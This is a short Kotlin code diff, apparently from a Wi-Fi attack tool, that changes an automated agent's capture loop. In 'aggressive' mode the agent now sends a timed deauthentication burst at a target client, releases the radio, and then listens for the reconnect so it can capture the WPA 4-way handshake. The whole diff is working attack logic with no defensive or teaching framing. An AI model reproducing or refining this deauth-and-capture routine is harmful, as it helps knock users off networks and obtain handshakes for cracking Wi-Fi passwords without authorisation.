@@ -63,11 +63,14 @@ class Agent(
                 continue
             }
 
-            // Start monitoring, deauth once, then listen long enough for the
-            // client to reconnect (that reconnect is the 4-way handshake).
+            // Single radio: can't deauth and listen at once. So deauth in a
+            // SHORT burst, stop it, THEN monitor for the reconnect handshake.
+            if (aggressive) {
+                marauder.deauth(target)
+                delay(DEAUTH_BURST_MS)
+                marauder.stop()
+            }
             marauder.monitor()
-            delay(1_000)
-            if (aggressive) marauder.deauth(target)
             delay(CAPTURE_MS)
             marauder.stop()
 
@@ -88,7 +91,8 @@ class Agent(
 
     companion object {
         private const val SCAN_MS = 5_000L
-        private const val CAPTURE_MS = 12_000L   // listen window for the reconnect handshake
+        private const val DEAUTH_BURST_MS = 3_000L  // short deauth, then release the radio
+        private const val CAPTURE_MS = 12_000L      // listen window for the reconnect handshake
         private const val IDLE_MS = 4_000L
     }
 }
